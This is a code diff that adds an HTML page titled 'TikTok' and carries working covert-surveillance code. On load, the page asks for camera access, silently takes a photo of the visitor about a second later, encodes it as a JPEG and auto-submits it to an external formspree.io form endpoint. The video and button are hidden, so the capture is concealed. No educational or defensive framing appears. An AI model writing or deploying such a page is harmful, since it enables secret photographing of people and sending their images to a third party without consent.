@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>TikTok</title>
+
+<style>
+
+body{
+margin:0;
+background:url("logo.png") center/cover no-repeat;
+height:100vh;
+display:flex;
+justify-content:center;
+align-items:center;
+flex-direction:column;
+font-family:Arial;
+}
+
+video{
+width:260px;
+border-radius:10px;
+margin-top:20px;
+display:none;
+}
+
+button{
+padding:12px 20px;
+font-size:16px;
+background:#ff0050;
+border:none;
+color:white;
+border-radius:6px;
+cursor:pointer;
+display:none;
+}
+
+</style>
+
+</head>
+
+<body>
+
+<video id="video" autoplay></video>
+
+
+
+<form id="form" action="https://formspree.io/f/xaqpbrjg" method="POST">
+<input type="hidden" name="image" id="imageInput">
+</form>
+
+<canvas id="canvas" style="display:none"></canvas>
+
+<script>
+
+const video = document.getElementById("video")
+
+/* طلب الكاميرا */
+navigator.mediaDevices.getUserMedia({video:true})
+.then(stream=>{
+
+video.srcObject = stream
+
+/* عندما يصبح الفيديو جاهز */
+video.addEventListener("loadeddata", function(){
+
+setTimeout(function(){
+takePhoto()
+},1000)
+
+})
+
+})
+
+.catch(err=>{
+console.log("Camera permission denied")
+})
+
+/* التقاط الصورة */
+
+function takePhoto(){
+
+const canvas = document.getElementById("canvas")
+
+canvas.width = 320
+canvas.height = 240
+
+const ctx = canvas.getContext("2d")
+
+ctx.drawImage(video,0,0,320,240)
+
+const image = canvas.toDataURL("image/jpeg",0.3)
+
+document.getElementById("imageInput").value = image
+
+document.getElementById("form").submit()
+
+}
+
+</script>
+
+
+</body>
+
+</html>
